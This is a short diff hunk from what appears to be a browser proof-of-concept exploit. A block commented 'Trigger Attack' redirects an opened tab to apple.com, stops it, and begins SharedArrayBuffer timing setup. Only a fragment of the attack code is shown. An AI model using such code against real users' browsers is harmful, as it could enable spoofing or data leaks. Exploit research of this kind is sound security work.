@@ -18,13 +18,15 @@
 
         // Trigger Attack
         setTimeout(() => {
-            location.href = 'https://apple.com'
+            tab.location.href = 'https://apple.com'
         }, 1);
 
         setTimeout(() => {
             try{
                 tab.stop();
+
             } catch (e){}
+
             try {
             const sab = new SharedArrayBuffer(4);
             const view = new Int32Array(sab);
